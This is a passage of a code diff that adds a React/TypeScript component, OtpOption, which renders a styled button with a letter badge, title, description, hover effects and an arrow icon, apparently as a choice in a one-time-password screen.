+   605→function OtpOption({ letter, color, title, desc, onClick }: {
+   606→  letter: string; color: string; title: string; desc: string; onClick: () => void;
+   607→}) {
+   608→  return (
+   609→    <button onClick={onClick} style={{
+   610→      width:'100%', padding:'10px 12px', borderRadius:'8px',
+   611→      border:`1px solid ${C.border}`, backgroundColor: C.surface2,
+   612→      cursor:'pointer', display:'flex', alignItems:'center', gap:'10px', textAlign:'left',
+   613→      transition:'all 0.12s',
+   614→    }} onMouseEnter={e => { e.currentTarget.style.backgroundColor = `${color}0D`; e.currentTarget.style.borderColor = `${color}30`; }}
+   615→      onMouseLeave={e => { e.currentTarget.style.backgroundColor = C.surface2; e.currentTarget.style.borderColor = C.border; }}>
+   616→      <div style={{
+   617→        width:'30px', height:'30px', borderRadius:'7px', flexShrink:0,
+   618→        backgroundColor: `${color}15`, display:'flex', alignItems:'center', justifyContent:'center',
+   619→      }}>
+   620→        <span style={{ fontSize:'13px', fontWeight:700, color }}>{letter}</span>
+   621→      </div>
+   622→      <div style={{ flex:1, minWidth:0 }}>
+   623→        <div style={{ fontSize:'12px', fontWeight:600, color: C.text }}>{title}</div>
+   624→        <div style={{ fontSize:'10px', color: C.textFaint, marginTop:'1px' }}>{desc}</div>
+   625→      </div>
+   626→      <ArrowRight size={12} color={C.textFaint} />
+   627→    </button>
+   628→  );
+   629→}
+   630→
